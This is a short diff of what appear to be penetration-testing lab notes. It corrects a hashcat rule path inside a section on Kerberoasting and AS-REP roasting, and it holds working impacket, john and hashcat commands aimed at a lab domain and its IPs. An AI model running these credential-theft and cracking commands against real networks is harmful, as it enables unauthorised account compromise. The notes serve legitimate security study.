@@ -167,7 +167,7 @@ or  when you don't have user info
  impacket-GetUserSPNs -request -dc-ip 172.16.214.10 MEDTECH.com/leon (PWD: rabbit:))    
  --> get administartor hash info
    john --wordlist=/usr/share/wordlists/rockyou.txt admin.txt  to crack hash
-  Note: try using best64.rule on hashcat `hashcat -m <hash-type> -a 0 <hashes-file> /usr/share/wordlists/rockyou.txt -r best64.rule`
+  Note: try using best64.rule on hashcat `hashcat -m <hash-type> -a 0 <hashes-file> /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule`
 
  impacket-GetNPUsers  -request -dc-ip 172.16.193.10 -outputfile hashes.asreproast medtech.com/joe:password  
 
